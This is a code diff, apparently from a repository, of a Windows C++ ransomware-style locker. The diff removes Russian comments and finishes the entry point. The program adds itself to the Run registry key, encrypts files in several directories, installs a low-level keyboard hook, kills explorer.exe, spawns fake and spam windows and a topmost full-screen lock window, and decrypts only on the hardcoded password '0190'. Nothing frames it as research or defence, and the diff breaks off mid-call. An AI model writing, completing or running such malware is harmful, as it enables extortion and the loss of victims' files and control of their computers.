@@ -25,7 +25,6 @@ static const wchar_t* FAKE_CMD_CLASS = L"FakeCmd";
 static const wchar_t* FAKE_TXT_CLASS = L"FakeTxt";
 static const wchar_t* SPAM_CLASS = L"SpamErr";
 
-// НОВЫЙ ПАРОЛЬ
 static const char* MASTER_PASSWORD = "0190";
 
 static int g_stage = 0; 
@@ -37,10 +36,9 @@ static HHOOK g_kbHook = nullptr;
 static bool g_running = true;
 static float g_rgb_hue = 0.0f;
 
-static int g_delay_seconds = 600; // 10 минут
+static int g_delay_seconds = 600;
 static bool g_input_enabled = false;
 
-// --- АВТОЗАПУСК (PERSISTENCE) ---
 void InstallPersistence() {
     HKEY hKey;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
@@ -51,7 +49,6 @@ void InstallPersistence() {
     }
 }
 
-// --- МУЗЫКА ---
 void PlayQuietMusic() {
     wchar_t exePath[MAX_PATH];
     GetModuleFileNameW(nullptr, exePath, MAX_PATH);
@@ -67,7 +64,6 @@ void PlayQuietMusic() {
 }
 void StopMusic() { mciSendStringW(L"close bgm", nullptr, 0, nullptr); }
 
-// --- ШИФРОВАНИЕ ---
 static void EncryptFile(const fs::path& p) {
     std::error_code ec;
     if (!fs::is_regular_file(p, ec)) return;
@@ -123,7 +119,7 @@ static void DecryptAllRoots() {
         }
     }
 }
-// Удаление из автозапуска после разблокировки
+
 void RemovePersistence() {
     HKEY hKey;
     if (RegOpenKeyExW(HKEY_CURRENT_USER, L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
@@ -134,7 +130,6 @@ void RemovePersistence() {
 
 static bool CheckPassword(const std::string& input) { return input == MASTER_PASSWORD; }
 
-// --- ХУК КЛАВИАТУРЫ ---
 static LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     if (nCode == HC_ACTION && !g_unlocked) {
         KBDLLHOOKSTRUCT* k = (KBDLLHOOKSTRUCT*)lParam;
@@ -146,7 +141,6 @@ static LRESULT CALLBACK KeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
     return CallNextHookEx(nullptr, nCode, wParam, lParam);
 }
 
-// --- УБИЙСТВО EXPLORER ---
 static void KillExplorer() {
     HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
     if (snap == INVALID_HANDLE_VALUE) return;
@@ -162,7 +156,6 @@ static void KillExplorer() {
     CloseHandle(snap);
 }
 
-// --- ФЕЙКОВЫЕ ОКНА ---
 static int g_cmd_line = 0;
 static LRESULT CALLBACK CmdProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     if (m == WM_PAINT) {
@@ -234,7 +227,6 @@ void SpawnChaosWindows() {
     }).detach();
 }
 
-// --- СПАМ-ОКНА ---
 static LRESULT CALLBACK SpamWndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
     if (m == WM_PAINT) {
         PAINTSTRUCT ps; HDC dc = BeginPaint(h, &ps);
@@ -304,7 +296,7 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
         else if (ch == VK_RETURN) {
             if (CheckPassword(g_input)) {
                 g_unlocked = true; g_running = false; StopMusic(); DecryptAllRoots();
-                RemovePersistence(); // Удаляем из автозапуска
+                RemovePersistence();
                 HWND hSpam = FindWindowExW(nullptr, nullptr, SPAM_CLASS, nullptr);
                 while (hSpam) { HWND next = FindWindowExW(nullptr, hSpam, SPAM_CLASS, nullptr); DestroyWindow(hSpam); hSpam = next; }
                 InvalidateRect(h, nullptr, TRUE);
@@ -419,12 +411,10 @@ static LRESULT CALLBACK WndProc(HWND h, UINT m, WPARAM w, LPARAM l) {
 }
 
 int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
-    // Проверка на повторный запуск
     CreateMutexW(nullptr, TRUE, L"BiomMutex");
     if (GetLastError() == ERROR_ALREADY_EXISTS) return 0;
     srand((unsigned int)time(NULL));
 
-    // Устанавливаем автозапуск
     InstallPersistence();
 
     PlayQuietMusic();
@@ -440,4 +430,13 @@ int WINAPI wWinMain(HINSTANCE hInst, HINSTANCE, LPWSTR, int) {
                 if (fs::exists(p, ec)) EncryptDirectory(p);
             }
         }
-    }).detac
+    }).detach();
+
+    WNDCLASSW wc = {0}; 
+    wc.lpfnWndProc = WndProc; 
+    wc.hInstance = hInst; 
+    wc.hCursor = LoadCursor(nullptr, IDC_ARROW); 
+    wc.lpszClassName = MAIN_CLASS; 
+    RegisterClassW(&wc);
+
+    g_hwnd = CreateWindowExW(WS_EX_TOPMOST | WS_EX_TOOLWINDOW, MAIN_CLASS, L"System", WS_POPUP | WS_VISIBLE, 0, 0, GetSystemMetrics(SM_CXSCREEN)
